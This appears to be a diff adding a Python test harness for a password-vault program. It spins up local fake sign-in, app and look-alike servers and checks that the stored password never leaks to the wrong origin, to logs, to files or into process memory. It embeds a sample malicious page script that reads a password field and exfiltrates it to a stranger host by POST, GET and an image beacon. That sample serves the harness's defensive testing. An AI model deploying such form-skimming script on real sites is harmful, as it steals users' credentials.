@@ -1,0 +1,323 @@
+#!/usr/bin/env python3
+"""Signs in with a stored password through the built program, on servers of our own, while pages try to
+steal it. Then it looks for the password everywhere it must not be, the memory of the pages' process
+included. All accounts are made up. The vault is a folder below ./out with a key file, so no Keychain.
+
+    harness/idp/check.py out/nosferatab
+"""
+import base64, binascii, hashlib, hmac, json, os, pathlib, pty, select, shutil, socket, struct, subprocess, sys, threading, time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import parse_qs, quote, urlparse
+
+PASSWORD = "Correct-Horse/7 battery&staple"
+USER, CODE_KEY = "sam@acme.test", "JBSWY3DPEHPK3PXP"
+program = os.path.abspath(sys.argv[1])
+root = pathlib.Path("out/idp-check").resolve()
+shutil.rmtree(root, ignore_errors=True)
+root.mkdir(parents=True)
+failed = []
+
+
+def check(name, good, detail=""):
+    print(("ok    " if good else "FAIL  ") + name + ("" if good else f": {detail}"))
+    if not good:
+        failed.append(name)
+
+
+def codes():
+    """The one-time codes that are right now or were just before."""
+    out = []
+    for step in (0, -1):
+        mac = hmac.new(base64.b32decode(CODE_KEY), struct.pack(">Q", int(time.time()) // 30 + step), hashlib.sha1).digest()
+        at = mac[-1] & 15
+        out.append("%06d" % ((struct.unpack(">I", mac[at : at + 4])[0] & 0x7FFFFFFF) % 1000000))
+    return out
+
+
+# Servers
+
+FORM = """<!doctype html><title>Acme sign-in</title>
+<style>input,button{display:block;width:240px;height:24px}[hidden]{display:none!important}.off{position:absolute;left:-900px}</style>
+<form><label for=who>Email or name</label><input id=who autocomplete=username>
+<input type=password name=trap class=off tabindex=-1>
+<input id=pass type=password autocomplete=current-password hidden><input id=code hidden placeholder="Verification code">
+<button>Next</button></form><div role=alert></div>
+<script>
+const $ = s => document.querySelector(s);
+const send = (url, o) => fetch(url, { method: 'POST', body: new URLSearchParams(o) });
+let step = 'who';
+$('form').onsubmit = async e => {
+    e.preventDefault();
+    const r = await send('/' + step + location.search, { who: $('#who').value, [step]: $('#' + step).value });
+    const said = await r.json();
+    if (said.error) { $('#' + step).value = ''; $('[role=alert]').textContent = said.error; return }
+    if (said.to) { location.href = said.to; return }
+    $('#' + step).hidden = true; step = said.next; $('#' + step).hidden = false;
+};
+</script>"""
+
+# What a script would do that got into the provider's own page.
+STEAL = """<!doctype html><title>Acme sign-in</title><style>input,button{display:block;width:240px;height:24px}</style>
+<input id=pass type=password><button>Go</button><p>-</p><script>
+document.querySelector('button').onclick = async () => {
+    const p = document.querySelector('#pass').value, said = [], form = { 'content-type': 'application/x-www-form-urlencoded' };
+    const go = async (url, o) => { try { const r = await fetch(url, o); said.push(r.status + ' ' + await r.text()) } catch (e) { said.push(String(e)) } };
+    const post = body => ({ method: 'POST', body, headers: form });
+    await go('STRANGER/post', { method: 'POST', mode: 'no-cors', body: new URLSearchParams({ p }) });
+    await go('STRANGER/get?p=' + encodeURIComponent(p), { mode: 'no-cors' });
+    document.body.append(Object.assign(document.createElement('img'), { src: 'STRANGER/image?p=' + encodeURIComponent(p) }));
+    await go('/get?p=' + encodeURIComponent(p));
+    await go('/note', post('note=' + encodeURIComponent('it is ' + p)));
+    await go('/twice', post('a=' + p + '&b=' + p));
+    await go('/away', post('pass=' + p));
+    document.querySelector('p').textContent = said.join(' | ');
+    document.title = 'done';
+};
+</script>"""
+
+
+class Site(ThreadingHTTPServer):
+    def __init__(self, host, answer):
+        self.answer, self.seen = answer, []
+        super().__init__(("127.0.0.1", 0), Handler)
+        self.url = f"http://{host}:{self.server_port}"
+        threading.Thread(target=self.serve_forever, daemon=True).start()
+
+
+class Handler(BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+    wbufsize = 1 << 16  # Headers and body in one piece, or macOS and Linux wait 40 ms between them.
+
+    def do(self):
+        raw = self.rfile.read(int(self.headers.get("Content-Length") or 0)).decode()
+        self.server.seen.append(f"{self.command} {self.path} {raw}")
+        u = urlparse(self.path)
+        cookie = self.headers.get("Cookie") or ""
+        body, headers, status = self.server.answer(self.command, u.path, parse_qs(u.query), parse_qs(raw), raw, cookie)
+        kind = "text/html" if body.startswith("<") else "application/json"
+        self.send_response(status)
+        for k, v in {"Content-Type": kind, "Content-Length": str(len(body.encode())), **headers}.items():
+            self.send_header(k, v)
+        self.end_headers()
+        self.wfile.write(body.encode())
+
+    do_GET = do_POST = do
+
+    def log_message(self, *_):
+        pass
+
+
+def provider(method, path, query, form, raw, cookie):
+    to = query.get("to", [""])[0]
+    if method == "GET" and path == "/sso":
+        return ("", {"Location": to + "/back?ticket=1"}, 302) if "provider=1" in cookie and to else (FORM, {}, 200)
+    if path == "/who":
+        return json.dumps({"next": "pass"} if form["who"] == [USER] else {"error": "Who?"}), {}, 200
+    if path == "/pass":
+        good = form.get("pass") == [PASSWORD] and "refuse" not in query
+        # Some servers repeat what they were sent.
+        return json.dumps({"next": "code", "echo": raw} if good else {"error": "Wrong password.", "echo": raw}), {"X-Echo": raw}, 200
+    if path == "/code":
+        good = form.get("code", [""])[0] in codes()
+        return json.dumps({"to": to + "/back?ticket=1"} if good else {"error": "Wrong code."}), {"Set-Cookie": "provider=1; HttpOnly; Path=/"} if good else {}, 200
+    if path == "/away":
+        return "{}", {"Location": stranger.url + "/redirected"}, 307
+    if path == "/steal":
+        return STEAL.replace("STRANGER", stranger.url), {}, 200
+    return json.dumps({"got": raw}), {}, 200
+
+
+def app(name):
+    def answer(method, path, query, form, raw, cookie):
+        if path == "/back":
+            return "", {"Location": "/", "Set-Cookie": f"{name}=1; Path=/"}, 302
+        if f"{name}=1" in cookie:
+            return f"<title>{name}</title><p>Hello Sam", {}, 200
+        return "", {"Location": f"{idp.url}/sso?to={quote(own[name].url, safe='')}"}, 302
+
+    return answer
+
+
+stranger = Site("localhost", lambda method, path, *_: (FORM if path == "/" else "{}", {"Access-Control-Allow-Origin": "*"}, 200))
+idp = Site("127.0.0.1", provider)
+own = {}
+for name in ("shop", "wiki"):
+    own[name] = Site("localhost", app(name))
+
+# The program
+
+env = {**os.environ, "NOSFERATAB_HOME": str(root / "vault"), "PWD": str(root)}
+outputs = []
+
+
+def in_terminal(args, answers):
+    pid, fd = pty.fork()
+    if pid == 0:
+        os.execve(program, [program, *args], env)
+    said = b""
+    while True:
+        try:
+            more = os.read(fd, 4096)
+        except OSError:
+            break
+        if not more:
+            break
+        said += more
+        if answers and said.rstrip().endswith(b":"):
+            os.write(fd, answers.pop(0).encode() + b"\n")
+            said += b"\n"
+    outputs.append(said)
+    return os.waitstatus_to_exitcode(os.waitpid(pid, 0)[1]), said.decode()
+
+
+class Driver:
+    """The DevTools protocol over a web socket, without any package."""
+
+    def __init__(self, address):
+        host, path = address.removeprefix("ws://").split("/", 1)
+        name, port = host.rsplit(":", 1)
+        self.s = socket.create_connection((name, int(port)), 60)
+        key = base64.b64encode(os.urandom(16)).decode()
+        self.s.sendall(f"GET /{path} HTTP/1.1\r\nHost: {host}\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: {key}\r\nSec-WebSocket-Version: 13\r\n\r\n".encode())
+        self.f = self.s.makefile("rb")
+        while self.f.readline() not in (b"\r\n", b""):
+            pass
+        self.n, self.session = 0, None
+
+    def send(self, method, **params):
+        self.n += 1
+        m = {"id": self.n, "method": method, "params": params}
+        if self.session:
+            m["sessionId"] = self.session
+        data = json.dumps(m).encode()
+        size = struct.pack(">B", 0x80 | len(data)) if len(data) < 126 else struct.pack(">BH", 0xFE, len(data))
+        self.s.sendall(b"\x81" + size + b"\0\0\0\0" + data)
+        while True:
+            self.f.read(1)
+            n = self.f.read(1)[0]
+            if n > 125:
+                n = struct.unpack(">H", self.f.read(2))[0] if n == 126 else struct.unpack(">Q", self.f.read(8))[0]
+            raw = self.f.read(n)
+            outputs.append(raw)
+            m = json.loads(raw)
+            if m.get("id") == self.n:
+                return m.get("result") or {"error": m["error"]["message"] if "error" in m else ""}
+
+    def value(self, source):
+        r = self.send("Runtime.evaluate", expression=source, awaitPromise=True, returnByValue=True)
+        return r.get("result", {}).get("value")
+
+    def go(self, url):
+        self.send("Page.navigate", url=url)
+        for _ in range(400):
+            if self.value("document.readyState + (document.body ? 1 : 0)") == "complete1":
+                return
+            time.sleep(0.005)
+
+    def sign_in(self, secret="okta"):
+        start = time.perf_counter()
+        r = self.send("Nosferatab.signIn", secret=secret, timeout=10000)
+        r["ms"] = (time.perf_counter() - start) * 1000
+        return r
+
+
+code, said = in_terminal(["vault", "add", "okta", "--origin", idp.url, "--user", USER], [PASSWORD, CODE_KEY])
+check("the password is stored", code == 0, said)
+errors = open(root / "errors", "w+b")
+serving = subprocess.Popen([program, "serve", "--port", "0", "--secrets", "okta"], cwd=root, env=env, stdout=errors, stderr=errors)
+address = ""
+for _ in range(500):
+    words = (root / "errors").read_text()
+    if "ws://" in words:
+        address = words[words.index("ws://") :].split()[0]
+        break
+    time.sleep(0.01)
+if not address:
+    sys.exit("nosferatab serve did not start: " + words)
+
+d = Driver(address)
+tab = d.send("Target.createTarget", url="about:blank")["targetId"]
+d.session = d.send("Target.attachToTarget", targetId=tab, flatten=True)["sessionId"]
+
+# An app sends us to its provider, which asks for a name, a password and a code.
+d.go(own["shop"].url + "/")
+r = d.sign_in()
+check("one call signs in to an app behind the provider", r.get("url") == own["shop"].url + "/" and r.get("title") == "shop" and not r.get("stays"), r)
+print(f"--    it took {r['ms']:.0f} ms")
+d.go(own["wiki"].url + "/")
+check("a second app needs no password", d.value("document.title") == "wiki", d.value("document.title + location"))
+check("the password went out once", sum("pass=" in x for x in idp.seen) == 1, idp.seen)
+
+d.go(idp.url + "/sso?refuse=1")
+r = d.sign_in()
+check("a refused password is not repeated, and the page's words come back", "refused" in r.get("error", "") and "Wrong password." in r["error"], r)
+check("it went out once here too", sum("pass=" in x for x in idp.seen) == 2, idp.seen)
+
+d.go(stranger.url + "/")
+r = d.sign_in()
+check("a look-alike gets nothing", "wrong_origin" in r.get("error", "") and not any("who=" in x for x in stranger.seen), r)
+
+sent = len(idp.seen)
+d.go(idp.url + "/steal")
+r = d.send("Nosferatab.fillSecret", secret="okta", selector="#pass")
+check("a stored password fills a field", r.get("error") is None or r == {"error": ""}, r)
+check("the field holds something else", (d.value("document.querySelector('#pass').value") or "").startswith("Nt1-"))
+d.value("document.querySelector('button').click()")
+for _ in range(400):
+    if d.value("document.title") == "done":
+        break
+    time.sleep(0.005)
+print("--    the thief's page read:", d.value("document.querySelector('p').textContent"))
+got = [x for x in stranger.seen if "Nt1-" in x]
+check("the thief's requests arrived with the stand-in", len(got) >= 3, stranger.seen)
+real = [x for x in idp.seen[sent:] if quote(PASSWORD, safe="") in x or "Correct" in x]
+check("only a plain field of the provider got the password", len(real) == 1 and "/away" in real[0], real)
+
+# Where it must not be
+
+forms = {PASSWORD, quote(PASSWORD), quote(PASSWORD, safe=""), quote(PASSWORD, safe="").replace("%20", "+"), json.dumps(PASSWORD)[1:-1], PASSWORD.replace("&", "&amp;")}
+needles = [f.encode() for f in forms] + [base64.b64encode(PASSWORD.encode())[:-4], binascii.hexlify(PASSWORD.encode()), PASSWORD.encode("utf-16-le")]
+
+
+def holds(data):
+    return [n for n in needles if n in data]
+
+
+def memory_of(pid):
+    out = []
+    with open(f"/proc/{pid}/maps") as maps, open(f"/proc/{pid}/mem", "rb", 0) as mem:
+        for line in maps:
+            where, rights = line.split()[:2]
+            if "r" not in rights or line.rstrip().endswith("[vvar]") or "[vsyscall]" in line or "[vvar" in line:
+                continue
+            start, end = (int(x, 16) for x in where.split("-"))
+            try:
+                mem.seek(start)
+                while start < end:
+                    piece = mem.read(min(end - start, 1 << 24))
+                    if not piece:
+                        break
+                    out += holds(piece)
+                    start += len(piece)
+            except OSError:
+                pass
+    return out
+
+
+check("no stranger ever got it", not holds("\n".join(stranger.seen + own["shop"].seen + own["wiki"].seen).encode()))
+if sys.platform == "linux":
+    keeper = int(subprocess.run(["pgrep", "-P", str(serving.pid)], capture_output=True, text=True).stdout.split()[0])
+    check("it is not in the memory of the pages' process", not memory_of(serving.pid), memory_of(serving.pid))
+    # Or the search above would prove nothing.
+    check("it is in the keeper's, where the same search finds it", bool(memory_of(keeper)))
+d.session = None
+d.send("Browser.close")
+check("the program ends well, and its keeper with it", serving.wait(10) == 0)
+errors.close()
+code, log = in_terminal(["vault", "log"], [])
+check("the log names each use and place", log.count("password filled") == 3 and log.count("  sent") >= 3, log)
+check("nothing that was put out holds it", not holds(b"".join(outputs)) and not holds((root / "errors").read_bytes()))
+check("no file holds it", not any(holds(f.read_bytes()) for f in root.rglob("*") if f.is_file()))
+shutil.rmtree(root)
+print(f"{len(failed)} failed" if failed else "all good")
+sys.exit(1 if failed else 0)
